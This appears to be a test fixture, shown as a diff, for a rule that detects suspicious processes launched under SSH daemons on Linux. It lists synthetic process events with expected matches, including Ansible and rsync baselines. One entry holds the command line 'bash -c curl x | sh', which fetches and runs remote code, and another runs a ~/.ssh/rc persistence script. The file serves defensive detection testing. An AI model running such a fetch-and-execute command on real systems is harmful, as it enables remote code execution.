@@ -1,0 +1,648 @@
+docs:
+- id: rc
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /bin/bash
+      name: bash
+      command_line: /bin/bash /home/bob/.ssh/rc
+      parent: {name: sshd}
+  match: true
+- id: oneshot
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: root}
+    process:
+      executable: /bin/bash
+      name: bash
+      command_line: bash -c curl x | sh
+      parent: {name: sshd}
+  match: true
+- id: dropbear
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/id
+      name: id
+      command_line: id
+      parent: {name: dropbear}
+  match: true
+- id: ansible-common
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+  match: true
+- id: ansible-common-h0
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T00:00:00Z'
+- id: ansible-common-h1
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T03:00:00Z'
+- id: ansible-common-h2
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T06:00:00Z'
+- id: ansible-common-h3
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T09:00:00Z'
+- id: ansible-common-h4
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T12:00:00Z'
+- id: ansible-common-h5
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T15:00:00Z'
+- id: ansible-common-h6
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T18:00:00Z'
+- id: ansible-common-h7
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T21:00:00Z'
+- id: ansible-common-h8
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T00:00:00Z'
+- id: ansible-common-h9
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T03:00:00Z'
+- id: ansible-common-h10
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T06:00:00Z'
+- id: ansible-common-h11
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T09:00:00Z'
+- id: ansible-common-h12
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T12:00:00Z'
+- id: ansible-common-h13
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T15:00:00Z'
+- id: ansible-common-h14
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T18:00:00Z'
+- id: ansible-common-h15
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T21:00:00Z'
+- id: ansible-common-h16
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-07T00:00:00Z'
+- id: ansible-common-h17
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-07T03:00:00Z'
+- id: ansible-common-h18
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-07T06:00:00Z'
+- id: ansible-common-h19
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-07T09:00:00Z'
+- id: ansible-common-h20
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/python3
+      name: python3
+      command_line: python3 /tmp/ansible-tmp/AnsiballZ_x.py
+      parent: {name: sshd}
+    '@timestamp': '2025-12-07T12:00:00Z'
+- id: rare-hist
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+  match: true
+- id: rare-hist-h0
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T00:00:00Z'
+- id: rare-hist-h1
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T03:00:00Z'
+- id: rare-hist-h2
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T06:00:00Z'
+- id: rare-hist-h3
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T09:00:00Z'
+- id: rare-hist-h4
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T12:00:00Z'
+- id: rare-hist-h5
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T15:00:00Z'
+- id: rare-hist-h6
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T18:00:00Z'
+- id: rare-hist-h7
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-05T21:00:00Z'
+- id: rare-hist-h8
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T00:00:00Z'
+- id: rare-hist-h9
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T03:00:00Z'
+- id: rare-hist-h10
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T06:00:00Z'
+- id: rare-hist-h11
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T09:00:00Z'
+- id: rare-hist-h12
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T12:00:00Z'
+- id: rare-hist-h13
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T15:00:00Z'
+- id: rare-hist-h14
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T18:00:00Z'
+- id: rare-hist-h15
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-06T21:00:00Z'
+- id: rare-hist-h16
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-07T00:00:00Z'
+- id: rare-hist-h17
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-07T03:00:00Z'
+- id: rare-hist-h18
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-07T06:00:00Z'
+- id: rare-hist-h19
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/bin/rsync
+      name: rsync
+      command_line: /usr/bin/rsync --server
+      parent: {name: sshd}
+    '@timestamp': '2025-12-07T09:00:00Z'
+- id: login-shell
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /bin/bash
+      name: bash
+      command_line: -bash
+      parent: {name: sshd}
+- id: sftp
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/lib/openssh/sftp-server
+      name: sftp-server
+      command_line: /usr/lib/openssh/sftp-server
+      parent: {name: sshd}
+- id: accepted
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /usr/sbin/sshd
+      name: sshd
+      command_line: 'sshd: [accepted]'
+      parent: {name: sshd}
+- id: other-parent
+  doc:
+    host:
+      os: {type: linux}
+      name: h1
+    event: {type: start}
+    user: {name: bob}
+    process:
+      executable: /bin/bash
+      name: bash
+      command_line: bash x
+      parent: {name: cron}
+matches: 4
